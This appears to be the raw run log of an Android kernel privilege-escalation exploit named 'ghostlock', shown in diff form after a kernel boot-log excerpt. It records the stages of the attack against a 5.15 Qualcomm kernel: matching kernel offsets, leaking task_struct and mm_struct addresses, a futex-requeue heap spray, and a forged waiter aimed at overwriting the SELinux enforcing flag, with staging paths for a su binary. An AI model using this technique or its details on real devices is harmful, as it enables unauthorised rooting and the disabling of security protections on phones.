+[-] PS| <6>[    6.423870][  T246] bt541_ts_device 1-0020: [TSP] bt541_power_control, 2
+[-] PS| <6>[    6.423870][  T246] 
+[-] PS| <6>[    6.423890][  T246] bt541_ts_device 1-0020: bt541_power_control: POWER_ON_SEQUENCE!
+[-] PS| <6>[    6.424859][  T246] bt541_ts_device 1-0020: zinitix_hw_reset: on = 1, gpio_reset = 412
+[-] PS| <3>[    6.456531][  T260] icnss2: SLATE rfa is enabled
+[-] PS| <6>[    6.497761][  T296] mpm_hr_counter: can't find DT node
+[-] PS| <6>[    6.497784][  T296] KPI: Bootloader start count = 78821
+[-] PS| <6>[    6.497789][  T296] KPI: Bootloader end count = 104094
+[-] PS| <6>[    6.497794][  T296] KPI: Bootloader load kernel count = 5739
+[-] PS| <6>[    6.497799][  T296] KPI: Kernel MPM timestamp = 324254
+[-] PS| <6>[    6.497803][  T296] KPI: Kernel MPM Clock frequency = 32768
+[-] PS| <6>[    6.518200][  T251] QCE50: __qce_get_device_tree_data: CE operating frequency is not defined, setting to default 100MHZ
+[-] PS| <6>[    6.518688][  T251] qcrypto 1b20000.qcrypto: QTI Crypto 5.6.0 device found @0x1b20000
+[-] PS| <6>[    6.518961][  T251] QCE50: qce_sps_init:  QTI MSM CE-BAM at 0x0000000001b04000 irq 16
+[-] PS| <6>[    6.526127][  T251] qcrypto 1b20000.qcrypto: qcrypto-ecb-aes
+[-] PS| <6>[    6.526156][  T251] qcrypto 1b20000.qcrypto: qcrypto-cbc-aes
+[-] PS| <6>[    6.526167][  T251] qcrypto 1b20000.qcrypto: qcrypto-ctr-aes
+[-] PS| <6>[    6.526177][  T251] qcrypto 1b20000.qcrypto: qcrypto-ecb-des
+[-] PS| <6>[    6.526201][  T251] qcrypto 1b20000.qcrypto: qcrypto-cbc-des
+[-] PS| <6>[    6.526213][  T251] qcrypto 1b20000.qcrypto: qcrypto-ecb-3des
+[-] PS| <6>[    6.526224][  T251] qcrypto 1b20000.qcrypto: qcrypto-cbc-3des
+[-] PS| <6>[    6.526236][  T251] qcrypto 1b20000.qcrypto: qcrypto-xts-aes
+[-] PS| <6>[    6.526247][  T251] qcrypto 1b20000.qcrypto: qcrypto-sha1
+[-] pstore: /sys/fs/pstore/dmesg-ramoops-0 tail done (400 of 754 lines)
+[-] pstore: /proc/sys/kernel/pstore open errno=2
+[*] cpu pair: main=0 consumer=1
+[*] runtime home=/data/local/tmp sock=/data/local/tmp/glroot.sock su=/data/local/tmp/su
+[*] runtime home=/data/local/tmp script=/data/local/tmp/.ghostlock_root.sh
+[*] [settle] churn metric = cpu-kwork-ji/s
+[*] [settle] waiting for the machine's own quietest moment (floor 0 cpu-kwork-ji/s, need 3 consecutive samples, min 90000ms, cap 180000ms, window 5000ms)
+[*] [settle] +5.0s cpu-kwork-ji/s=30 thr<=37 (best=30) quiet=1/3
+[*] [settle] +10.0s cpu-kwork-ji/s=11 thr<=13 (best=11) quiet=2/3
+[*] [settle] +15.0s cpu-kwork-ji/s=17 thr<=13 (best=11) quiet=0/3
+[*] [settle] +20.0s cpu-kwork-ji/s=13 thr<=13 (best=11) quiet=1/3
+[*] [settle] +25.0s cpu-kwork-ji/s=11 thr<=13 (best=11) quiet=2/3
+[*] [settle] +30.0s cpu-kwork-ji/s=13 thr<=13 (best=11) quiet=3/3
+[*] [settle] +35.0s cpu-kwork-ji/s=15 thr<=13 (best=11) quiet=0/3
+[*] [settle] +40.0s cpu-kwork-ji/s=24 thr<=13 (best=11) quiet=0/3
+[*] [settle] +45.0s cpu-kwork-ji/s=59 thr<=13 (best=11) quiet=0/3
+[*] [settle] +50.0s cpu-kwork-ji/s=17 thr<=13 (best=11) quiet=0/3
+[*] [settle] +55.0s cpu-kwork-ji/s=24 thr<=13 (best=11) quiet=0/3
+[*] [settle] +60.0s cpu-kwork-ji/s=16 thr<=13 (best=11) quiet=0/3
+[*] [settle] +65.0s cpu-kwork-ji/s=13 thr<=13 (best=11) quiet=1/3
+[*] [settle] +70.0s cpu-kwork-ji/s=12 thr<=13 (best=11) quiet=2/3
+[*] [settle] +75.0s cpu-kwork-ji/s=17 thr<=13 (best=11) quiet=0/3
+[*] [settle] +80.0s cpu-kwork-ji/s=14 thr<=13 (best=11) quiet=0/3
+[*] [settle] +85.0s cpu-kwork-ji/s=11 thr<=13 (best=11) quiet=1/3
+[*] [settle] +90.0s cpu-kwork-ji/s=13 thr<=13 (best=11) quiet=2/3
+[*] [settle] +95.0s cpu-kwork-ji/s=16 thr<=13 (best=11) quiet=0/3
+[*] [settle] +100.0s cpu-kwork-ji/s=12 thr<=13 (best=11) quiet=1/3
+[*] [settle] +105.0s cpu-kwork-ji/s=13 thr<=13 (best=11) quiet=2/3
+[*] [settle] +110.0s cpu-kwork-ji/s=13 thr<=13 (best=11) quiet=3/3
+[+] [settle] firing: cpu-kwork-ji/s=13 (best=11, floor=0) after 110000ms, 22 samples
+[*] kernel: 5.15.144-android13-8-gc8ae98590581-ab151
+[*] no external offsets match at /data/local/tmp/offsets.json
+[+] offsets matched: 5.15.144-android13-8-gc8ae98590581-ab151
+[*] soc: qcom/other; kernel_phys_load=0x40000000
+[*] init_cred image=ffffffc00ab7cab8 alias=ffffff8002b7cab8
+[*] perf task: 0xffffff80636d1200 (843/1024 votes, 109 candidates near init_task discarded)
+[*] leaked current task_struct 0xffffff80636d1200 (for the forged waiter)
+[*] direct map: dram=1774 MB -> end=ffffff80ddcc8000 (was ffffff9000000000)
+[*] iomem cache: no usable dump, keeping the built-in geometry
+[+] startup context pid=5179 uid=2000 euid=2000 gid=2000 egid=2000 boot_ms=260060 attr=u:r:shell:s0 enforce=1
+[+] startup limits pid=5179 NoNewPrivs=0 Seccomp=0 Seccomp_filters=0
+[+] build config pid=5179 label=ghostlock_dace slide=pselect main=pselect route=multicast mcast_off=96
+[+] p0 profile pid=5179 phys_offset=0000000040000000 kernel_phys_load=0000000040000000 delta=0000000000000000 slide_logger=ffffff8002a81e00 bootid_data=ffffff8002d3fb91 init_task=ffffff8002bc26c0 root_tg=ffffff8002cd1ac0 sysctl_bootid=ffffff8002d3fb91
+[+] state pid=5179 ce=unlocked procs=602 memfree=146632 kB memavail=872088 kB swapfree=1362172 kB zone_free=36658 zone_managed=454244 pcp_sum=1129 pcp_max=429 batch=63 high=452 mm_struct=240/15/240 alloc_pages_per_s=13
+[*] p0 kernel_phys_load=0000000040000000 delta=0000000000000000
+[+] mm slab order=2 source=offsets entry slab=16384 bytes
+[*] perf task: 0xffffff8049455a00 (879/1024 votes, 73 candidates near init_task discarded)
+[*] perf task: 0xffffff8049453600 (924/1024 votes, 34 candidates near init_task discarded)
+[*] perf task: 0xffffff8049454800 (916/1024 votes, 47 candidates near init_task discarded)
+[*] perf task: 0xffffff8049456c00 (848/1024 votes, 78 candidates near init_task discarded)
+[*] perf task: 0xffffff8049451200 (895/1024 votes, 57 candidates near init_task discarded)
+[*] perf task: 0xffffff80323bdd80 (7/1024 votes, 1006 candidates near init_task discarded)
+[*] owner pool: 7 tasks
+[*]   owner[0]=0xffffff8049455a00
+[*]   owner[1]=0xffffff8049453600
+[*]   owner[2]=0xffffff8049454800
+[*]   owner[3]=0xffffff8049456c00
+[*]   owner[4]=0xffffff8049451200
+[*]   owner[5]=0xffffff80323bdd80
+[*]   owner[6]=0xffffff80636d1200
+[*] main thread running on cpu=0
+[*] [T+0ms] exploit start
+[-] GHOSTLOCK_FORCE_W1=1 -> running W1 although SELinux already reads permissive
+[*] [T+8ms] pre-W1 drain
+[*] W1 payload: child-node (stores base+0x100)
+[*] W1: SELinux attempt 1/5
+[*] === W1: SELinux === target=0xffffff8002d240f8 mode=1 leaf=0
+[*] [T+214ms]   heap spray start
+[*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+[*] [spray] mm spray + kernelsnitch ready (cpu=4) +451ms
+[*] [spray] finding futex collisions... +999ms
+[*] [spray] early collision screen 16/7 at 31%
+[*] [spray] futex collisions found +2615ms
+[*] [spray] mm_struct leaked=0xffffff801d412400 +2657ms
+[*] [spray] leaked=ffffff801d412400 slab_base=ffffff801d410000 frag_order=2
+[-] lock: PAGE_LOCK -- fake_lock=ffffff801d410e80 (= page + LOCK_OFF, upstream layout)
+[-] task override: fake_task=ffffff8049455a00 fake_task2=ffffff8049453600 (real owner-pool tasks)
+[*] owner diag: src=pool route_owner=[0000000000000000 0000000000000000] pool_count=7 walk_seq=2 leaked_current=ffffff80636d1200
+[*] owner diag: pool=[ffffff8049455a00 ffffff8049453600 ffffff8049454800 ffffff8049456c00 ffffff8049451200 ffffff80323bdd80 ffffff80636d1200 0000000000000000]
+[*] owner diag: picked task=ffffff8049455a00 task2=ffffff8049453600 payload_base=ffffff801d410000 FAKE_TASK_OFF=0x1280 FAKE_TASK2_OFF=0x2c00  => walk touches task+pi_lock(real) or page+0x1b04(planted)
+[*] payload waiter@ffffff801d411180 compact=1 child=1 value=ffffff801d410100 target=ffffff8002d240f8
+[*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+[*]   pi_tree    = {pc=ffffff801d410100 right=0 left=ffffff8002d240f8} -> 0x...7c4 *(target)=value  [upstream shape]
+[*]   store bytes: 00 01 41 (enforcing/checkreqprot/initialized)
+[*] [churn] 25 cpu-kwork-ji/s memfree=88080 kB memavail=815764 kB
+[*] [slab] whole prepare: mm 832->800 (-32) slabs 52->50 (-2)
+[*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=0) pool(held=0 seed=0 rel_pairs=0) mov_pages=0 mov_us=0
+[*] [spray] payload ready +2819ms
+[*] prepare_kernel_page ok attempt=1 +2985ms
+[*] [T+3202ms]   heap spray done
+[*] witness[W1: SELinux]: no worker yet (child not rooted) -- page ffffff801d410000 unverified
+[*] owner thread tid=8241 cpu=0
+[*] waiter thread tid=8240 cpu=0
+[*] waiter futex armed tid=8240 cpu=0 wait_sec=1
+[*] main requeue target waiter_tid=8240 self=5179 cpu=0
+[*] main requeue ret=-1 errno=35 (EDEADLK as upstream expects)
+[*]   [ckpt] post-requeue enforce=1 (waiting for the walk)
+[*]   [ckpt] t+0ms enforce=1
+[*] waiter futex done tid=8240 cpu=0 ret=-1 errno=11 sigusr1=1
+[*] mcast route enter walk#1 self=8240 cpu=0 waiter_tid=8240 page=ffffff801d410000 lock=ffffff801d410e80 task=ffffff8002bc26c0 target=ffffff8002d240f8 value=ffffff801d410100 off=96 attempts=3 probe=0 restamp=50000
+[*] mcast shape=A tri=0 pc=ffffff8002d240f0 right=ffffff801d410100 left=0000000000000000 lock=ffffff801d410e80 task=ffffff8049455a00
+[-] mcast stamp=EXACT (upstream: 2 qwords only, no triple/fill/lock_slots) task@+90=ffffff8002bc26c0 lock@+98=ffffff801d410e80
+[*] mcast route seq=1 walk#1 lock=ffffff801d410e80 prev_ret=0 prev_errno=0 calls=0 success=0 restamps=0 self=8240 cpu=0
+[-] STAMP VERDICT NOW: setsockopt ret=-1 errno=99 opt_len=264 (EINVAL=22 => nothing copied; EADDRNOTAVAIL=99 => copied then rejected; 0 => accepted) off=96
+[-] FULLFIELD trial=1 off=0x0 waiter=[0x0,0x58) task@+0x30=ffffff8002bc26c0
+[-] FULLFIELD page claim: lock=ffffff801d410e80 +0x08(rb_root)=ffffff801d411180 +0x10(rb_leftmost)=ffffff801d411180 +0x18(owner)=ffffff801d411281 w0=ffffff801d411180 w0->lock=ffffff801d410e80
+[*]   [ckpt] t+100ms enforce=1
+[*] consumer thread tid=8242 cpu=1 (target=1 preferred=1)
